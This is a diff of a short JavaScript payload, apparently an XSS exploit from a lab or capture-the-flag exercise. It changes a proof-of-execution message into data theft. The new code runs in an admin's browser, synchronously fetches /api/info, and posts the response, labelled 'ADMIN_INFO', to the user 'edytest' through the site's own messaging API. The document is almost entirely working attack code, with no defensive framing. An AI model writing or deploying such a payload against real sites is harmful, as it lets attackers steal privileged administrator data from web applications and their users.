@@ -1,12 +1,23 @@
 (() => {
-  const xhr = new XMLHttpRequest();
+  let resultado = "";
 
-  xhr.open("POST", "/api/messages", false);
-  xhr.setRequestHeader("Content-Type", "application/json");
+  try {
+    const info = new XMLHttpRequest();
+    info.open("GET", "/api/info", false);
+    info.send();
 
-  xhr.send(JSON.stringify({
+    resultado = "ADMIN_INFO=" + info.responseText;
+  } catch (error) {
+    resultado = "ERROR_INFO=" + error;
+  }
+
+  const enviar = new XMLHttpRequest();
+  enviar.open("POST", "/api/messages", false);
+  enviar.setRequestHeader("Content-Type", "application/json");
+
+  enviar.send(JSON.stringify({
     to: "edytest",
-    message: "XSS_SINCRONO_EJECUTADO_POR_ADMIN",
+    message: resultado,
     url: ""
   }));
 })();
